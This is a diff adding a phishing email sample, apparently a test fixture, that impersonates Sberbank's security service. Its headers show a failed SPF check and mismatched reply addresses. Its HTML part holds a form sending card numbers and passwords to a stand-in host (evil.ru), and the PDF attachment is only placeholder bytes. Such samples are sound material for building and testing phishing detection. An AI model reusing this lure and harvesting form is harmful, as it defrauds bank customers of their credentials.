@@ -1,0 +1,40 @@
+From: "Служба безопасности Сбербанка" <support@sber-secure.ru>
+Reply-To: support-reply@evil-mail.ru
+Return-Path: <bounce@evil-mail.ru>
+Date: Wed, 04 Nov 2026 10:15:00 +0300
+Message-ID: <20261104091501.7a2b1c@mail.example.com>
+Authentication-Results: mx.example.com; spf=fail smtp.helo=suspect.example.net; dkim=none
+Subject: =?UTF-8?Q?=D0=9D=D0=B5=D0=BE=D0=B1=D1=85=D0=BE=D0=B4=D0=B8=D0=BC=D0=BE=20=D0=BF=D0=BE=D0=B4=D1=82=D0=B2=D0=B5=D1=80=D0=B4=D0=B8=D1=82=D1=8C=20=D1=81=D1=87=D1=91=D1=82?=
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUND-1"
+
+--BOUND-1
+Content-Type: text/plain; charset=UTF-8
+Content-Transfer-Encoding: 8bit
+
+Уважаемый клиент, срочно подтвердите счёт по ссылке:
+https://sber-secure-pay.ru/verify?id=993
+
+Служба безопасности
+
+--BOUND-1
+Content-Type: text/html; charset=UTF-8
+Content-Transfer-Encoding: 8bit
+
+<html><head><title>Подтверждение счёта</title></head>
+<body>
+<form action="https://evil.ru/pay" method="POST">
+<input type="hidden" name="op" value="steal">
+<input type="text" name="card">
+<input type="password" name="pass">
+</form>
+<a href="https://sber-secure-pay.ru/verify?id=993">Подтвердить</a>
+</body></html>
+
+--BOUND-1
+Content-Type: application/pdf; name="invoice.pdf"
+Content-Disposition: attachment; filename="invoice.pdf"
+Content-Transfer-Encoding: base64
+
+c3R1YiBwYXlsb2FkIGJ5dGVz
+--BOUND-1--
